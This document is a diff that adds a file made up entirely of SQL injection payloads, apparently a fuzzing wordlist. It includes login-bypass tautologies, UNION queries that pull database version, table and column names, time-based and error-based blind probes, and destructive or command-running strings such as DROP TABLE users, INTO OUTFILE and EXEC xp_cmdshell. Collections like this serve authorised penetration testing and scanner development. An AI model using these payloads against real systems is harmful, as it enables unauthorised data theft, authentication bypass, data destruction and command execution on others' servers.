@@ -1,0 +1,56 @@
+'
+"
+\
+';
+"
+`;
+' OR '1'='1
+" OR "1"="1
+' OR '1'='1' --
+' OR '1'='1' #
+' OR 1=1 --
+' OR 1=1 #
+") OR ("1"="1
+') OR ('1'='1
+' OR 'a'='a
+admin' --
+admin'#
+admin'/*
+admin' OR '1'='1
+admin' OR '1'='1' --
+admin' OR '1'='1' #
+' UNION SELECT NULL --
+' UNION SELECT NULL,NULL --
+' UNION SELECT NULL,NULL,NULL --
+' UNION SELECT 1,2,3 --
+' UNION SELECT user(),version(),database() --
+' UNION ALL SELECT 1,2,3 --
+' UNION SELECT table_name FROM information_schema.tables --
+' UNION SELECT column_name FROM information_schema.columns --
+' AND 1=1 --
+' AND 1=2 --
+' AND SLEEP(5) --
+' AND SLEEP(5) #
+' AND BENCHMARK(50000000,MD5(1)) --
+'; WAITFOR DELAY '0:0:5' --
+' OR SLEEP(5) --
+' XOR SLEEP(5) --
+1'; SELECT SLEEP(5) --
+1' AND (SELECT * FROM (SELECT(SLEEP(5)))a) --
+1' AND IF(1=1,SLEEP(5),0) --
+1' ORDER BY 1 --
+1' ORDER BY 100 --
+' AND ASCII(SUBSTRING(@@version,1,1))>52 --
+' AND (SELECT COUNT(*) FROM information_schema.tables)>0 --
+' OR EXISTS(SELECT * FROM users) --
+' OR 1=1 LIMIT 1 --
+' OR 1=1 INTO OUTFILE '/tmp/x' --
+'; DROP TABLE users --
+'; INSERT INTO users VALUES(1,'a','b') --
+'; EXEC xp_cmdshell('dir') --
+' AND 1=CONVERT(int,(SELECT @@version)) --
+' AND 1=CAST((SELECT @@version) AS int) --
+extractvalue(1,concat(0x7e,(SELECT @@version)))
+updatexml(1,concat(0x7e,(SELECT @@version)),1)
+1' AND extractvalue(1,concat(0x7e,user())) --
+1' AND updatexml(1,concat(0x7e,user()),1) --
